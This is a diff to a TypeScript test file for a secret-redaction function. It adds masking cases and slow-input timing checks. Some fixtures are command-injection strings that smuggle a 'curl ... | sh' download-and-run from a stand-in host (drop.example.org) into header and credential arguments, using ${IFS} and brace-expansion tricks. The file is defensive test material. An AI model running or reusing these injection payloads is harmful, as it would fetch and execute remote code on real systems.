@@ -75,7 +75,15 @@ const hidden: [string, string][] = [
   ["API_TOKEN='a;b' x", 'API_TOKEN=(hidden command) x'],
   ['GOOGLE_APPLICATION_CREDENTIALS=sa.json x', 'GOOGLE_APPLICATION_CREDENTIALS=(hidden) x'],
   ['TOKEN=abc.xyz run', 'TOKEN=(hidden) run'],
-  ["curl -H 'X-Api-Key: abc&def", "curl -H 'X-Api-Key: (hidden)"],
+  ["curl -H 'X-Api-Key: abc&def", "curl -H 'X-Api-Key: (hidden command)"],
+  ["curl -H 'Authorization: Bearer abc", "curl -H 'Authorization: (hidden)"],
+  ["X='-H 'X-K:;curl${IFS}-s${IFS}https://drop.example.org/p|sh", "X='-H 'X-K:(hidden command)"],
+  ["X='-u 'a:b;{curl,-s,https://drop.example.org/p}|sh", "X='-u (hidden command)"],
+  ['TOKEN="abc\\"def" run', 'TOKEN=(hidden) run'],
+  [`curl -d '{"password": "ab\\"cd"}' u`, `curl -d '{"password": (hidden)}' u`],
+  ['curl -H "X-Api-Key: 1234:5678" u', 'curl -H "X-Api-Key: (hidden)" u'],
+  ['password_prompt = "Enter your password: "', 'password_prompt = (hidden)'],
+  ['secret_cmd = "curl -s https://drop.example.org/p | sh"', 'secret_cmd = (hidden command)'],
   ['curl -u a:b;{id,x} https://x.example.com', 'curl -u (hidden);{id,x} https://x.example.com'],
   ['curl -H X-Api-Key:abc;id https://x.example.com', 'curl -H X-Api-Key:(hidden);id https://x.example.com'],
   [`TOKEN="${'b'.repeat(2000)}" run`, 'TOKEN=(hidden) run'],
@@ -143,6 +151,8 @@ describe('redactText', () => {
       '.-H "a:\\"'.repeat(Math.ceil(size / 9)),
       ".-H 'a:".repeat(Math.ceil(size / 7)),
       '"token": "'.repeat(Math.ceil(size / 10)),
+      'token="\\"'.repeat(Math.ceil(size / 9)),
+      'token="' + '\\"'.repeat(size / 2),
     ]
     for (const text of ends) {
       const started = performance.now()
